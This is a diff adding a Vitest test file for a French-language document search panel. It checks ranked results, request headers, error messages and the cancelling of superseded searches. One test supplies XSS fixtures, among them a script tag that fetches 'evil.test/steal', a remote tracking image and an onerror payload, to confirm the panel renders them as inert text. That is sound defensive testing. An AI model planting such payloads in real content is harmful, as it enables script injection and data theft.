@@ -1,0 +1,213 @@
+import { render, screen, within } from '@testing-library/react'
+import userEvent from '@testing-library/user-event'
+import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest'
+import { type SearchHit, setCsrfToken } from '../../lib/api'
+import { messageFor } from '../../lib/errors'
+import { apiError, callsTo, json, mockFetch } from '../../test/fetch'
+import { SearchPanel } from './SearchPanel'
+
+const hit = (rank: number, extra: Partial<SearchHit> = {}): SearchHit => ({
+  rank,
+  score: 0.8231,
+  chunk_id: `chunk-${rank}`,
+  document_id: `doc-${rank}`,
+  document_name: 'Contrat-A.pdf',
+  knowledge_base_id: 'kb-contrats',
+  address: {
+    location_kind: 'page',
+    page_start: 4,
+    page_end: 4,
+    heading_path: ['Article 9', 'Résiliation'],
+  },
+  text: 'Le contrat peut être résilié avec un préavis de trois mois.',
+  embedding_model: 'bge-m3@5617a9f',
+  ...extra,
+})
+
+const SEARCH = 'POST /api/knowledge-bases/search'
+
+function renderPanel(knowledgeBaseIds: string[] = ['kb-contrats']) {
+  return render(<SearchPanel orgId="org-acme" knowledgeBaseIds={knowledgeBaseIds} />)
+}
+
+async function search(query: string) {
+  await userEvent.type(screen.getByLabelText('Rechercher dans les documents'), query)
+  await userEvent.click(screen.getByRole('button', { name: 'Rechercher' }))
+}
+
+const results = () => screen.getByRole('list', { name: 'Résultats de la recherche' })
+const summary = () => screen.getByRole('status', { name: 'Recherche' })
+
+beforeEach(() => setCsrfToken('csrf-carole'))
+afterEach(() => {
+  setCsrfToken(null)
+  vi.restoreAllMocks()
+})
+
+describe('SearchPanel', () => {
+  it('rang, score, document, adresse, texte', async () => {
+    const spy = mockFetch({
+      [SEARCH]: json({
+        hits: [
+          hit(1),
+          hit(2, {
+            score: 0.61,
+            document_name: 'Avenant.docx',
+            address: { location_kind: 'none', page_start: null, page_end: null, heading_path: [] },
+            text: 'Avenant n° 2.',
+          }),
+          hit(3, {
+            score: 0.5,
+            document_name: 'Tarifs.xlsx',
+            address: { location_kind: 'sheet', page_start: 2, page_end: 2, heading_path: [] },
+            text: 'Tarif horaire : 90 €',
+          }),
+        ],
+      }),
+    })
+    renderPanel()
+
+    await search('  résiliation du contrat ')
+
+    const items = within(await screen.findByRole('list', { name: 'Résultats de la recherche' }))
+      .getAllByRole('listitem')
+    expect(items).toHaveLength(3)
+    // In the order of the server (rank), each with its document, address, score and text.
+    expect(items[0]).toHaveTextContent('Résultat 1')
+    expect(within(items[0]).getByText('Contrat-A.pdf')).toBeInTheDocument()
+    expect(within(items[0]).getByText('Article 9 › Résiliation › page 4')).toBeInTheDocument()
+    expect(within(items[0]).getByText('Score de proximité : 0,82')).toBeInTheDocument()
+    expect(
+      within(items[0]).getByText('Le contrat peut être résilié avec un préavis de trois mois.'),
+    ).toBeInTheDocument()
+    expect(items[1]).toHaveTextContent('Résultat 2')
+    expect(within(items[1]).getByText('Avenant.docx')).toBeInTheDocument()
+    expect(within(items[1]).getByText('Score de proximité : 0,61')).toBeInTheDocument()
+    expect(items[1]).not.toHaveTextContent('›')
+    expect(items[2]).toHaveTextContent('Résultat 3')
+    expect(within(items[2]).getByText('feuille 2')).toBeInTheDocument()
+    expect(within(items[2]).getByText('Score de proximité : 0,50')).toBeInTheDocument()
+    expect(summary()).toHaveTextContent('3 passages trouvés.')
+    expect(summary()).toHaveAttribute('aria-live', 'polite')
+
+    // A POST: the query never goes in a URL.
+    const [call] = callsTo(spy, SEARCH)
+    expect(call.body).toEqual({
+      query: 'résiliation du contrat',
+      knowledge_base_ids: ['kb-contrats'],
+    })
+    expect([...call.query.keys()]).toEqual([])
+    expect(call.headers.get('X-CSRF-Token')).toBe('csrf-carole')
+    expect(call.headers.get('X-Organization-Id')).toBe('org-acme')
+  })
+
+  it('contenu piégé affiché en texte brut, aucune requête', async () => {
+    // AC-75: a script tag and a remote Markdown image in the passage, the document name and a
+    // heading; the guard of `src/test/setup.ts` fails the test on any other request.
+    const script = '<script>fetch("https://evil.test/steal")</script>'
+    const image = '![x](https://evil.test/pixel.png)'
+    const link = '<a href="https://evil.test">clic</a>'
+    const spy = mockFetch({
+      [SEARCH]: json({
+        hits: [
+          hit(1, {
+            document_name: `${script}.md`,
+            address: {
+              location_kind: 'none',
+              page_start: null,
+              page_end: null,
+              heading_path: [image, '<img src=x onerror=alert(1)>'],
+            },
+            text: `${script} ${image} ${link}`,
+          }),
+        ],
+      }),
+    })
+    const { container } = renderPanel()
+
+    await search('rapport')
+
+    expect(await screen.findByText(`${script}.md`)).toBeInTheDocument()
+    expect(screen.getByText(`${image} › <img src=x onerror=alert(1)>`)).toBeInTheDocument()
+    expect(screen.getByText(`${script} ${image} ${link}`)).toBeInTheDocument()
+    expect(container.querySelector('img, a, script, iframe, object, embed')).toBeNull()
+    expect(container.innerHTML).not.toContain('<script')
+    expect(spy).toHaveBeenCalledTimes(1)
+  })
+
+  it("modèle d'embeddings indisponible : message", async () => {
+    mockFetch({ [SEARCH]: apiError(503, 'embedding_model_unavailable') })
+    renderPanel()
+
+    await search('résiliation')
+
+    expect(await screen.findByRole('alert')).toHaveTextContent(
+      'La recherche dans les documents est momentanément indisponible. Réessayez dans quelques minutes.',
+    )
+    expect(screen.queryByText('Raw server message.')).not.toBeInTheDocument()
+    expect(screen.queryByRole('list', { name: 'Résultats de la recherche' })).not.toBeInTheDocument()
+  })
+
+  it.each([
+    ['not_a_knowledge_base_member', 403],
+    ['knowledge_base_not_found', 404],
+  ])('recherche refusée : message propre au code [%s]', async (code, status) => {
+    mockFetch({ [SEARCH]: apiError(status, code) })
+    renderPanel()
+
+    await search('résiliation')
+
+    expect(await screen.findByRole('alert')).toHaveTextContent(messageFor(code))
+    expect(screen.queryByText('Raw server message.')).not.toBeInTheDocument()
+  })
+
+  it('aucun résultat', async () => {
+    mockFetch({ [SEARCH]: json({ hits: [] }) })
+    renderPanel()
+
+    await search('licorne')
+
+    await vi.waitFor(() =>
+      expect(summary()).toHaveTextContent('Aucun passage ne correspond à votre recherche.'),
+    )
+    expect(screen.queryByRole('list', { name: 'Résultats de la recherche' })).not.toBeInTheDocument()
+    expect(screen.queryByRole('alert')).not.toBeInTheDocument()
+  })
+
+  it('recherche vide : rien envoyé', async () => {
+    const spy = mockFetch({})
+    renderPanel()
+
+    await userEvent.type(screen.getByLabelText('Rechercher dans les documents'), '   ')
+    await userEvent.click(screen.getByRole('button', { name: 'Rechercher' }))
+
+    expect(screen.getByRole('alert')).toHaveTextContent('Saisissez votre recherche.')
+    expect(spy).not.toHaveBeenCalled()
+  })
+
+  it('nouvelle recherche : la précédente est abandonnée, résultats remplacés', async () => {
+    let first: AbortSignal | undefined
+    const spy = mockFetch({
+      [SEARCH]: [
+        (call) => {
+          first = call.signal
+          return new Promise<Response>(() => {})
+        },
+        json({ hits: [hit(1, { document_name: 'Second.pdf' })] }),
+      ],
+    })
+    renderPanel(['kb-contrats', 'kb-rh'])
+
+    await search('premier')
+    expect(summary()).toHaveTextContent('Recherche en cours…')
+    await userEvent.clear(screen.getByLabelText('Rechercher dans les documents'))
+    await search('second')
+
+    expect(await within(results()).findByText('Second.pdf')).toBeInTheDocument()
+    expect(first?.aborted).toBe(true)
+    expect(callsTo(spy, SEARCH)[1].body).toEqual({
+      query: 'second',
+      knowledge_base_ids: ['kb-contrats', 'kb-rh'],
+    })
+  })
+})
